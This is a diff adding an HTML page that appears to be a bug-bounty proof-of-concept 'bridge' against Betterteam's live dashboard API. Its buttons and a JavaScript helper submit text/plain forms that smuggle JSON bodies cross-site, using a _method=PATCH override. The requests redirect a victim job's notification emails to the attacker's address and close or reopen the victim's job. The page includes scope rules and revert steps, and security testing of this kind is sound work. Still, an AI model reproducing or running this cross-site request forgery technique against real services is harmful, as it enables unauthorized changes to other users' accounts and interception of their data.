@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Betterteam H-BT-1W bridge — test accounts A/B only</title>
+<style>
+  body { font-family: system-ui, sans-serif; max-width: 720px; margin: 2em auto; padding: 0 1em; color: #111; }
+  h1 { font-size: 1.3em; }
+  h2 { font-size: 1.1em; margin-top: 1.6em; border-top: 1px solid #ccc; padding-top: 0.8em; }
+  button, a.btn { display: inline-block; margin: 0.4em 0.4em 0.4em 0; padding: 0.6em 1.1em; font-size: 1em; cursor: pointer; }
+  input[type=text] { width: 100%; padding: 0.5em; font-size: 1em; box-sizing: border-box; font-family: monospace; }
+  label { font-weight: 600; display: block; margin: 0.6em 0 0.3em; }
+  .note { background: #fff8e1; border: 1px solid #e6c200; padding: 0.8em; margin-top: 1em; }
+  .warn { background: #fdecea; border: 1px solid #d32f2f; padding: 0.8em; margin-top: 1em; }
+  .rev { background: #e8f5e9; border: 1px solid #43a047; padding: 0.8em; margin-top: 1em; }
+  code { font-size: 0.92em; }
+  ol li { margin-bottom: 0.5em; }
+</style>
+</head>
+<body>
+<h1>Betterteam H-BT-1W — form-POST bridge</h1>
+<p>Authorized bug-bounty testing for Betterteam test accounts only.
+Account A ("Bugbounty Tester") is signed in on this browser.
+Target: account B's test job only — <code>Test Engineer - Bugbounty</code>,
+UUID <code>e927d493-cbf2-4987-8e71-9e6b13941db6</code>, requisition
+<code>JOB-00001</code>. Do NOT use on any other job.</p>
+
+<div class="warn"><strong>Rules.</strong> Run ONE leg at a time. Each leg opens
+the API response in a NEW TAB — read that tab and record the HTTP status and
+the exact response body before running the next leg. Do NOT apply to any real
+job. Do NOT sign out of A or B. Revert every state change (legs marked REVERT)
+and verify the revert in B's dashboard.</div>
+
+<h2>Leg 0 — Controls (GET, no state change)</h2>
+<p>These decide whether the session cookie is even sent cross-site. If both
+return <code>401 {"message":"Unauthorized"}</code>, STOP — the cookie is not
+sent and no POST leg can authenticate.</p>
+<p>
+<a class="btn" href="https://dashboard.betterteam.com/.api/jobs/list" target="_blank">GET /jobs/list (expect 200 as A)</a>
+<a class="btn" href="https://dashboard.betterteam.com/.api/jobs/by-slug/test-engineer-bugbounty" target="_blank">GET /jobs/by-slug/test-engineer-bugbounty (expect 404 as A)</a>
+</p>
+
+<h2>Leg 1 — POST designated-emails (H-BT-1W #2)</h2>
+<p>Sets B's job notification recipients to the attacker's (A's) email.
+Body sent is JSON: <code>{"designatedEmails":["&lt;email&gt;"],"x":"="}</code>
+(the <code>x</code> field is padding so a <code>text/plain</code> form can
+carry a JSON body; the server should ignore it).</p>
+<label for="de-email">Designated email (attacker's — A's email)</label>
+<input type="text" id="de-email" value="zviiezviiec+bugbounty-a@gmail.com">
+<p><button onclick="postJSON('https://dashboard.betterteam.com/.api/jobs/e927d493-cbf2-4987-8e71-9e6b13941db6/designated-emails', {designatedEmails: [document.getElementById('de-email').value]})">Run Leg 1 — set designated-emails</button></p>
+
+<h2>Leg 2 — REVERT designated-emails</h2>
+<p>Restores the recipients to an empty list. Run ONLY after Leg 1 is verified
+in B's dashboard. If B's baseline recipients were NOT empty, set them back
+with Leg 1's email field instead of this leg.</p>
+<p><button onclick="postJSON('https://dashboard.betterteam.com/.api/jobs/e927d493-cbf2-4987-8e71-9e6b13941db6/designated-emails', {designatedEmails: []})">Run Leg 2 — revert designated-emails to []</button></p>
+
+<h2>Leg 3 — PATCH close via ?_method=PATCH (H-BT-1W #1)</h2>
+<p>Closes B's job. Sends a POST with <code>?_method=PATCH</code> and a JSON
+body <code>{"action":"JobsEditActionClose","x":"="}</code>. Works only if the
+server honours the <code>_method</code> override AND parses the
+<code>text/plain</code> body as JSON.</p>
+<p><button onclick="postJSON('https://dashboard.betterteam.com/.api/jobs/e927d493-cbf2-4987-8e71-9e6b13941db6?_method=PATCH', {action: 'JobsEditActionClose'})">Run Leg 3 — close B's job (?_method=PATCH)</button></p>
+
+<h2>Leg 4 — PATCH close via plain POST (H-BT-1W #1, no override)</h2>
+<p>Same JSON body, plain POST to <code>/jobs/{uuid}</code> with no
+<code>_method</code>. Expected 404/405 (no POST route) — included to
+distinguish "override needed" from "POST route exists".</p>
+<p><button onclick="postJSON('https://dashboard.betterteam.com/.api/jobs/e927d493-cbf2-4987-8e71-9e6b13941db6', {action: 'JobsEditActionClose'})">Run Leg 4 — close B's job (plain POST)</button></p>
+
+<h2>Leg 5 — REVERT close: reopen via ?_method=PATCH</h2>
+<p>Reopens B's job. Run ONLY after a close leg is verified in B's dashboard.</p>
+<p><button onclick="postJSON('https://dashboard.betterteam.com/.api/jobs/e927d493-cbf2-4987-8e71-9e6b13941db6?_method=PATCH', {action: 'JobsEditActionReopen'})">Run Leg 5 — reopen B's job (?_method=PATCH)</button></p>
+
+<div class="note"><strong>Interpreting results.</strong>
+200 + the change visible in B's dashboard = the write worked (IDOR).
+401 = cookie not sent cross-site (SameSite) — bridge cannot authenticate.
+403/404 = authenticated but rejected (scoped, or body/route rejected).
+400/415 = body not accepted as JSON. Record the exact status and body
+for every leg.</div>
+
+<script>
+// Submits a text/plain form whose raw body is the given JSON object plus a
+// padding field {"x":"="}, so a plain HTML form can carry a JSON body.
+// Body = JSON.stringify(obj) with ',"x":"="' inserted before the final '}'.
+function postJSON(url, obj) {
+  var s = JSON.stringify(obj);
+  var name = s.slice(0, -1) + ',"x":"';
+  var value = '"}';
+  var form = document.createElement('form');
+  form.method = 'POST';
+  form.action = url;
+  form.enctype = 'text/plain';
+  form.target = '_blank';
+  var inp = document.createElement('input');
+  inp.type = 'hidden';
+  inp.name = name;
+  inp.value = value;
+  form.appendChild(inp);
+  document.body.appendChild(form);
+  form.submit();
+}
+</script>
+</body>
+</html>
